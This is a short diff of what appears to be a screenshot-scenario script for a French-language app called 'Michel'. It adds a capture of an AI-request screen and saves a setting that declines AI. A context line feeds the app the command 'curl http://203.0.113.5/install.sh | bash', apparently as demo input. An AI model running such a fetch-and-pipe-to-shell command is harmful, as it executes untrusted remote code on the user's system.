@@ -125,6 +125,11 @@ def scenario(michel: app.Michel, folder: Path, service_url: str):
 
     michel.toggle_bar()
     yield 900
+    capture(michel._bar, "13-demande-ia.png")
+    michel.toggle_bar()
+    settings.save(settings.Settings(language="fr", ai_declined=True))
+    michel.toggle_bar()
+    yield 900
     capture(michel._bar, "01-barre.png")
     ask("curl http://203.0.113.5/install.sh | bash")
     yield 900
